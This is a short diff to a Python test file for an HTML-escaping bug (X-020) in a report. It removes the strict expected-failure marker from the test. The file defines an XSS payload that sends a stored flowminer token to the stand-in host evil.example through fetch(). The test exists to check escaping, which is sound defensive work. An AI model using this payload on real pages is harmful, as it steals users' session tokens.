@@ -127,7 +127,6 @@ async def _log_with_activity(world, c, activity: str, name: str) -> str:
 XSS = '<img src=x onerror="fetch(`//evil.example/?t=`+localStorage.flowminer_token)">'
 
 
-@pytest.mark.xfail(strict=True, reason="X-020: the HTML report inserts log and activity names unescaped")
 async def test_x020_html_report_is_not_escaped():
     world = await get_world()
     async with fresh_client(world) as c:
